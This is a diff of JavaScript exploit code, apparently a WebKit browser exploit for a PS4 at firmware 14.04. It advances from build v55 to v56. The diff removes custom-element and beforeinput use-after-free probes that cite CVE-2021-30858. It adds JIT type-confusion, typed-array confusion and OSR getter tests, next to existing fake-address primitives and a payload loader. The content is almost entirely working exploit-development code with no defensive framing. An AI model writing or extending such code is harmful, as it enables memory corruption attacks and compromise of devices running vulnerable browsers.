@@ -443,321 +443,254 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- CUSTOM ELEMENTS + BEFOREINPUT UAF (v55) ---
-    // v54: ShadowDOM=true, customElements=object, beforeinput=true!
-    // Custom Element lifecycle callbacks (disconnectedCallback, connectedCallback)
-    // go through DIFFERENT code paths than DOMNodeRemoved.
-    // beforeinput fires BEFORE editing — exact CVE-2021-30858 vector.
+    // --- JIT + WEBGL + TYPE CONFUSION PROBE (v56) ---
+    // v53-v55: ALL DOM UAF patterns handled safely. WebKit is well-hardened.
+    // Pivoting to JIT compiler bugs and alternative native code paths.
 
-    // === Test 1: Custom Element disconnectedCallback UAF ===
-    logger.info('=== Test 1: CE disconnectedCallback ===');
+    // === Probe: JIT, WebGL, Canvas ===
+    logger.info('=== Probe: JIT + WebGL + APIs ===');
     (function() {
-      var ceCount = 0;
-      var evilClass = function() {};
+      var t0 = Date.now();
+      var sum = 0;
+      for (var i = 0; i < 5000000; i++) sum += i;
+      var elapsed = Date.now() - t0;
+      logger.info('JIT speed: 5M adds in ' + elapsed + 'ms (JIT=' + (elapsed < 200 ? 'LIKELY' : 'maybe-no') + ')');
+    })();
+
+    try {
+      var c = document.createElement('canvas');
+      var gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+      logger.info('WebGL=' + (gl ? gl.getParameter(gl.VERSION) : 'null'));
+      if (gl) {
+        logger.info('GLSL=' + gl.getParameter(gl.SHADING_LANGUAGE_VERSION));
+        logger.info('Renderer=' + gl.getParameter(gl.RENDERER));
+        logger.info('MaxTexSize=' + gl.getParameter(gl.MAX_TEXTURE_SIZE));
+      }
+    } catch(e) { logger.info('WebGL err: ' + e.message); }
+
+    try {
+      var c2 = document.createElement('canvas');
+      var gl2 = c2.getContext('webgl2');
+      logger.info('WebGL2=' + (gl2 ? 'true' : 'false'));
+    } catch(e) { logger.info('WebGL2 err: ' + e.message); }
+
+    logger.info('designMode=' + document.designMode);
+    logger.info('structuredClone=' + (typeof structuredClone));
+    logger.info('performance.now=' + (typeof performance !== 'undefined' && typeof performance.now === 'function'));
+    try {
+      var ws = typeof WebSocket;
+      logger.info('WebSocket=' + ws);
+    } catch(e) { logger.info('WebSocket err'); }
+
+    // === Test 1: JIT type confusion — train int, switch to double ===
+    logger.info('=== Test 1: JIT int→double confusion ===');
+    (function() {
+      function hot1(a, i) {
+        return a[i] + 1;
+      }
+      var arr1 = [1, 2, 3, 4, 5];
+      for (var j = 0; j < 200000; j++) hot1(arr1, j % 5);
+
+      var dblArr = [1.1, 2.2, 3.3, 4.4, 5.5];
+      var r1 = hot1(dblArr, 0);
+      logger.info('int→dbl: hot1(dbl,0)=' + r1 + ' (expect 2.1)');
+      logger.info('int→dbl: hot1(dbl,4)=' + hot1(dblArr, 4) + ' (expect 6.5)');
+
+      var objArr = [{x:1}, {x:2}];
       try {
-        evilClass = class extends HTMLElement {
-          disconnectedCallback() {
-            ceCount++;
-            if (ceCount > 1) return;
-            logger.info('CE: disconnectedCallback #' + ceCount);
-            var p = this.parentNode;
-            if (p) {
-              logger.info('CE: clearing parent innerHTML');
-              p.innerHTML = '';
-            }
-          }
+        var r1b = hot1(objArr, 0);
+        logger.info('int→obj: hot1(obj,0)=' + r1b);
+      } catch(e) {
+        logger.info('int→obj err: ' + e.message);
+      }
+    })();
+
+    // === Test 2: JIT Structure transition confusion ===
+    logger.info('=== Test 2: JIT structure transition ===');
+    (function() {
+      function hot2(o) {
+        var x = o.a;
+        var y = o.b;
+        return x + y;
+      }
+      for (var j = 0; j < 200000; j++) hot2({a: j, b: j+1});
+
+      var evil = {a: 1};
+      Object.defineProperty(evil, 'b', {
+        get: function() {
+          delete evil.a;
+          evil.a = 1.1;
+          return 2;
+        }
+      });
+      var r2 = hot2(evil);
+      logger.info('struct: hot2(evil)=' + r2 + ' (expect 3 or 3.1)');
+    })();
+
+    // === Test 3: JIT array length caching ===
+    logger.info('=== Test 3: JIT array length cache ===');
+    (function() {
+      function hot3(a) {
+        var len = a.length;
+        var sum = 0;
+        for (var i = 0; i < len; i++) sum += a[i];
+        return sum;
+      }
+      for (var j = 0; j < 100000; j++) hot3([1,2,3,4,5]);
+
+      var evil3 = [1, 2, 3, 4, 5];
+      Object.defineProperty(evil3, 'length', {
+        get: function() { return 100; }
+      });
+      try {
+        var r3 = hot3(evil3);
+        logger.info('lenCache: sum=' + r3);
+      } catch(e) {
+        logger.info('lenCache err: ' + e.message);
+      }
+
+      var proxy3 = new Proxy([1, 2, 3, 4, 5], {
+        get: function(t, p) {
+          if (p === 'length') return 100;
+          return t[p];
+        }
+      });
+      try {
+        var r3b = hot3(proxy3);
+        logger.info('lenProxy: sum=' + r3b + ' (leak if >15)');
+      } catch(e) {
+        logger.info('lenProxy err: ' + e.message);
+      }
+    })();
+
+    // === Test 4: JIT with arguments length confusion ===
+    logger.info('=== Test 4: JIT arguments ===');
+    (function() {
+      function hot4() {
+        var sum = 0;
+        for (var i = 0; i < arguments.length; i++) sum += arguments[i];
+        return sum;
+      }
+      for (var j = 0; j < 200000; j++) hot4(1, 2, 3);
+
+      var r4a = hot4(1);
+      var r4b = hot4(1, 2, 3, 4, 5, 6, 7, 8, 9, 10);
+      logger.info('args: hot4(1)=' + r4a + ' hot4(1..10)=' + r4b);
+    })();
+
+    // === Test 5: Reflect.construct type confusion ===
+    logger.info('=== Test 5: Reflect.construct ===');
+    (function() {
+      try {
+        var confused = Reflect.construct(Uint32Array, [8], Float64Array);
+        logger.info('RC: constructor=' + confused.constructor.name);
+        logger.info('RC: instanceof U32=' + (confused instanceof Uint32Array));
+        logger.info('RC: instanceof F64=' + (confused instanceof Float64Array));
+        logger.info('RC: length=' + confused.length + ' BYTES_PER_ELEMENT=' + confused.BYTES_PER_ELEMENT);
+        logger.info('RC: byteLength=' + confused.byteLength);
+
+        try {
+          Float64Array.prototype.set.call(confused, [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8]);
+          logger.info('RC: F64.set OK');
+          var dv = new DataView(confused.buffer);
+          logger.info('RC: dv[0]=0x' + (dv.getUint32(0, true)>>>0).toString(16));
+          logger.info('RC: dv[4]=0x' + (dv.getUint32(4, true)>>>0).toString(16));
+          logger.info('RC: dv[28]=0x' + (dv.getUint32(28, true)>>>0).toString(16));
+          logger.info('RC: buffer.byteLength=' + confused.buffer.byteLength);
+        } catch(e) {
+          logger.info('RC.set err: ' + e.message);
+        }
+      } catch(e) {
+        logger.info('RC err: ' + e.message);
+      }
+    })();
+
+    // === Test 6: Array.prototype.concat species ===
+    logger.info('=== Test 6: concat species ===');
+    (function() {
+      try {
+        var arr6 = [1.1, 2.2, 3.3];
+        arr6.constructor = { };
+        arr6.constructor[Symbol.species] = function(len) {
+          logger.info('concat species called len=' + len);
+          return new Float64Array(len);
         };
-        customElements.define('evil-one', evilClass);
-
-        var container = document.createElement('div');
-        for (var i = 0; i < 10; i++) {
-          var el = document.createElement('evil-one');
-          el.textContent = 'CE' + i;
-          container.appendChild(el);
+        var result6 = Array.prototype.concat.call(arr6, [4.4, 5.5]);
+        logger.info('concat: type=' + result6.constructor.name + ' len=' + result6.length);
+        if (result6 instanceof Float64Array) {
+          logger.info('concat: F64! byteLength=' + result6.byteLength);
+          var dv6 = new DataView(result6.buffer);
+          for (var di = 0; di < Math.min(result6.byteLength, 48); di += 8) {
+            logger.info('  [' + (di/8) + ']=0x' + (dv6.getUint32(di+4, true)>>>0).toString(16) + '_' + (dv6.getUint32(di, true)>>>0).toString(16));
+          }
         }
-        document.body.appendChild(container);
-        logger.info('CE: children=' + container.childNodes.length);
-
-        try {
-          container.removeChild(container.firstChild);
-          logger.info('CE: removeChild OK, children=' + container.childNodes.length);
-        } catch(e) {
-          logger.info('CE: removeChild err: ' + e.message);
-        }
-
-        try { document.body.removeChild(container); } catch(e) {}
       } catch(e) {
-        logger.info('CE test1 err: ' + e.message);
+        logger.info('concat err: ' + e.message);
       }
     })();
 
-    // === Test 2: beforeinput + DOM modification (CVE-2021-30858 vector) ===
-    logger.info('=== Test 2: beforeinput + DOM mod ===');
+    // === Test 7: JIT OSR with side-effecting getter ===
+    logger.info('=== Test 7: JIT OSR getter ===');
     (function() {
-      var div = document.createElement('div');
-      div.contentEditable = 'true';
-      div.innerHTML = '<p id="bi1">first paragraph</p><p id="bi2">second paragraph</p><p id="bi3">third paragraph</p>';
-      document.body.appendChild(div);
-      div.focus();
+      var stealLen = -1;
+      var stealBuf = null;
+      function hot7(arr) {
+        var total = 0;
+        for (var i = 0; i < arr.length; i++) {
+          total += arr[i];
+        }
+        return total;
+      }
 
-      var sel = window.getSelection();
-      var r = document.createRange();
-      r.selectNodeContents(div);
-      sel.removeAllRanges();
-      sel.addRange(r);
+      for (var j = 0; j < 100000; j++) hot7([1,2,3,4,5]);
 
-      var biTriggered = false;
-      div.addEventListener('beforeinput', function(evt) {
-        if (biTriggered) return;
-        biTriggered = true;
-        logger.info('beforeinput: type=' + evt.inputType + ' cancelable=' + evt.cancelable);
-        logger.info('beforeinput: target ranges=' + (evt.getTargetRanges ? evt.getTargetRanges().length : 'N/A'));
-        div.innerHTML = '<p>REPLACED_BEFORE_INPUT</p>';
-        logger.info('beforeinput: innerHTML replaced, NOT cancelling');
+      var evil7 = new Array(100);
+      for (var e7 = 0; e7 < 100; e7++) evil7[e7] = e7;
+      Object.defineProperty(evil7, '50', {
+        get: function() {
+          evil7.length = 5;
+          evil7.fill(0);
+          return 999;
+        }
       });
-
       try {
-        document.execCommand('delete');
-        logger.info('bi: delete OK innerHTML=' + div.innerHTML.substring(0,100));
+        var r7 = hot7(evil7);
+        logger.info('OSR: sum=' + r7 + ' evil7.length=' + evil7.length);
       } catch(e) {
-        logger.info('bi: delete err: ' + e.message);
+        logger.info('OSR err: ' + e.message);
       }
-
-      try { document.body.removeChild(div); } catch(e) {}
     })();
 
-    // === Test 3: beforeinput insertText + replace DOM ===
-    logger.info('=== Test 3: beforeinput insertText ===');
+    // === Test 8: JIT megamorphic IC ===
+    logger.info('=== Test 8: megamorphic ===');
     (function() {
-      var div = document.createElement('div');
-      div.contentEditable = 'true';
-      div.innerHTML = '<b>bold</b><i>italic</i><u>under</u>';
-      document.body.appendChild(div);
-      div.focus();
-
-      var sel = window.getSelection();
-      var r = document.createRange();
-      r.selectNodeContents(div);
-      sel.removeAllRanges();
-      sel.addRange(r);
-
-      var bi3Count = 0;
-      div.addEventListener('beforeinput', function(evt) {
-        bi3Count++;
-        if (bi3Count > 1) return;
-        logger.info('bi3: type=' + evt.inputType);
-        while (div.firstChild) div.removeChild(div.firstChild);
-        var newP = document.createElement('p');
-        newP.textContent = 'INJECTED';
-        div.appendChild(newP);
-        logger.info('bi3: replaced content before insertText');
-      });
-
-      try {
-        document.execCommand('insertText', false, 'HELLO');
-        logger.info('bi3: insertText OK innerHTML=' + div.innerHTML.substring(0,100));
-      } catch(e) {
-        logger.info('bi3: insertText err: ' + e.message);
+      function hot8(o) { return o.x; }
+      for (var j = 0; j < 50000; j++) {
+        var obj = {};
+        for (var k = 0; k < (j % 20); k++) obj['p' + k] = k;
+        obj.x = j;
+        hot8(obj);
       }
 
-      try { document.body.removeChild(div); } catch(e) {}
-    })();
-
-    // === Test 4: CE connectedCallback during appendChild chain ===
-    logger.info('=== Test 4: CE connectedCallback ===');
-    (function() {
+      var ab8 = new ArrayBuffer(32);
+      var dv8 = new DataView(ab8);
+      dv8.setUint32(0, 0xDEADBEEF, true);
       try {
-        var ccCount = 0;
-        customElements.define('evil-two', class extends HTMLElement {
-          connectedCallback() {
-            ccCount++;
-            if (ccCount > 1) return;
-            logger.info('CE connected #' + ccCount);
-            var p = this.parentNode;
-            if (p && p.childNodes.length > 1) {
-              logger.info('CE: removing sibling during connect');
-              try {
-                p.removeChild(p.lastChild);
-              } catch(e) {
-                logger.info('CE connect remove err: ' + e.message);
-              }
-            }
-          }
-        });
-
-        var container = document.createElement('div');
-        container.innerHTML = '<span>existing1</span><span>existing2</span>';
-        document.body.appendChild(container);
-
-        var ce = document.createElement('evil-two');
-        ce.textContent = 'CE_INSERT';
-        container.insertBefore(ce, container.firstChild);
-        logger.info('CE connect: children=' + container.childNodes.length);
-        for (var ci = 0; ci < container.childNodes.length; ci++) {
-          logger.info('  child[' + ci + ']=' + container.childNodes[ci].textContent);
-        }
-
-        try { document.body.removeChild(container); } catch(e) {}
+        var r8 = hot8(ab8);
+        logger.info('mega: hot8(AB)=' + r8 + ' type=' + typeof r8);
       } catch(e) {
-        logger.info('CE test4 err: ' + e.message);
+        logger.info('mega err: ' + e.message);
+      }
+
+      try {
+        var r8b = hot8(dv8);
+        logger.info('mega: hot8(DV)=' + r8b + ' type=' + typeof r8b);
+      } catch(e) {
+        logger.info('mega DV err: ' + e.message);
       }
     })();
 
-    // === Test 5: CE + Shadow DOM + slot redistribution ===
-    logger.info('=== Test 5: CE + Shadow DOM ===');
-    (function() {
-      try {
-        customElements.define('shadow-host', class extends HTMLElement {
-          constructor() {
-            super();
-            this.attachShadow({mode: 'open'});
-            this.shadowRoot.innerHTML = '<div id="sr"><slot></slot></div>';
-          }
-          disconnectedCallback() {
-            logger.info('shadow-host: disconnected');
-          }
-        });
-
-        var host = document.createElement('shadow-host');
-        host.innerHTML = '<span slot="">light1</span><span slot="">light2</span>';
-        document.body.appendChild(host);
-
-        logger.info('shadow: host.shadowRoot=' + (host.shadowRoot ? 'exists' : 'null'));
-        logger.info('shadow: slotted=' + host.shadowRoot.querySelector('slot').assignedNodes().length);
-
-        host.addEventListener('DOMNodeRemoved', function(evt) {
-          logger.info('shadow: DOMNodeRemoved target=' + evt.target.nodeName);
-          host.innerHTML = '';
-          logger.info('shadow: cleared light DOM');
-        });
-
-        try {
-          host.removeChild(host.firstChild);
-          logger.info('shadow: removeChild OK, children=' + host.childNodes.length);
-          logger.info('shadow: slotted after=' + host.shadowRoot.querySelector('slot').assignedNodes().length);
-        } catch(e) {
-          logger.info('shadow removeChild err: ' + e.message);
-        }
-
-        try { document.body.removeChild(host); } catch(e) {}
-      } catch(e) {
-        logger.info('shadow test err: ' + e.message);
-      }
-    })();
-
-    // === Test 6: CE adoptedCallback during document move ===
-    logger.info('=== Test 6: CE adoptedCallback ===');
-    (function() {
-      try {
-        customElements.define('evil-adopt', class extends HTMLElement {
-          adoptedCallback(oldDoc, newDoc) {
-            logger.info('CE adopted: from ' + (oldDoc ? oldDoc.title : 'null'));
-            var p = this.parentNode;
-            if (p) {
-              p.innerHTML = '';
-              logger.info('CE adopted: cleared parent');
-            }
-          }
-          disconnectedCallback() {
-            logger.info('CE adopt-disconnect');
-          }
-        });
-
-        var container = document.createElement('div');
-        var ce = document.createElement('evil-adopt');
-        ce.textContent = 'ADOPT_ME';
-        container.appendChild(ce);
-        container.appendChild(document.createElement('span'));
-        document.body.appendChild(container);
-
-        var newDoc = document.implementation.createHTMLDocument('target');
-        try {
-          newDoc.body.appendChild(document.adoptNode(container));
-          logger.info('adopt: moved OK, container.children=' + container.childNodes.length);
-          logger.info('adopt: container.ownerDocument=' + container.ownerDocument.title);
-        } catch(e) {
-          logger.info('adopt err: ' + e.message);
-        }
-      } catch(e) {
-        logger.info('CE adopt err: ' + e.message);
-      }
-    })();
-
-    // === Test 7: beforeinput getTargetRanges + modify ===
-    logger.info('=== Test 7: targetRanges + modify ===');
-    (function() {
-      var div = document.createElement('div');
-      div.contentEditable = 'true';
-      div.innerHTML = '<p>AAAA</p><p>BBBB</p><p>CCCC</p><p>DDDD</p>';
-      document.body.appendChild(div);
-      div.focus();
-
-      var sel = window.getSelection();
-      var r = document.createRange();
-      r.setStart(div.querySelector('p').firstChild, 0);
-      r.setEnd(div.querySelectorAll('p')[2].firstChild, 4);
-      sel.removeAllRanges();
-      sel.addRange(r);
-
-      var trTriggered = false;
-      div.addEventListener('beforeinput', function(evt) {
-        if (trTriggered) return;
-        trTriggered = true;
-        var ranges = evt.getTargetRanges ? evt.getTargetRanges() : [];
-        logger.info('tr: targetRanges=' + ranges.length);
-        for (var ri = 0; ri < ranges.length; ri++) {
-          logger.info('  range[' + ri + ']: start=' + ranges[ri].startContainer.nodeName + ':' + ranges[ri].startOffset);
-          logger.info('  range[' + ri + ']: end=' + ranges[ri].endContainer.nodeName + ':' + ranges[ri].endOffset);
-        }
-        div.querySelectorAll('p')[1].remove();
-        div.querySelectorAll('p')[1].remove();
-        logger.info('tr: removed middle paragraphs, children=' + div.childNodes.length);
-      });
-
-      try {
-        document.execCommand('delete');
-        logger.info('tr: delete OK innerHTML=' + div.innerHTML.substring(0,100));
-      } catch(e) {
-        logger.info('tr: delete err: ' + e.message);
-      }
-
-      try { document.body.removeChild(div); } catch(e) {}
-    })();
-
-    // === Test 8: Rapid CE connect/disconnect cycle ===
-    logger.info('=== Test 8: rapid CE cycle ===');
-    (function() {
-      try {
-        customElements.define('evil-rapid', class extends HTMLElement {
-          connectedCallback() {
-            if (this._moved) return;
-            this._moved = true;
-            var newDoc = document.implementation.createHTMLDocument('');
-            newDoc.body.appendChild(this);
-          }
-        });
-
-        var container = document.createElement('div');
-        document.body.appendChild(container);
-        var el = document.createElement('evil-rapid');
-        el.textContent = 'RAPID';
-
-        try {
-          container.appendChild(el);
-          logger.info('rapid: el.parentNode=' + (el.parentNode ? el.parentNode.nodeName : 'null'));
-          logger.info('rapid: el.ownerDocument=' + el.ownerDocument.title);
-          logger.info('rapid: container.children=' + container.childNodes.length);
-        } catch(e) {
-          logger.info('rapid err: ' + e.message);
-        }
-
-        try { document.body.removeChild(container); } catch(e) {}
-      } catch(e) {
-        logger.info('rapid test err: ' + e.message);
-      }
-    })();
-
-    throw new Error('v55 CE + beforeinput test complete');
+    throw new Error('v56 JIT + probe complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
@@ -1778,7 +1711,7 @@ async function load_payload() {
 // ============================================================
 async function main() {
   logger.init();
-  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v55 ===');
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v56 ===');
 
   try {
     version.init();
